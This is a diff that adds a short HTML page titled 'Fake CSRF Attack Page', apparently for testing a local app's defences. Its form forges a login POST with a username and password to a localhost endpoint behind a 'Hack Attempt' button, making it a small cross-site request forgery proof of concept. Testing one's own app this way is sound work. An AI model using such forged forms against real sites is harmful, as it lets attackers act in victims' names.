@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+<body>
+
+<h2>Fake CSRF Attack Page</h2>
+
+<form action="http://127.0.0.1:8080/login/?next=/" method="POST">
+  <input type="text" name="username" value="victimuser">
+  <input type="password" name="password" value="1234">
+  <button type="submit">Hack Attempt</button>
+</form>
+
+</body>
+</html>
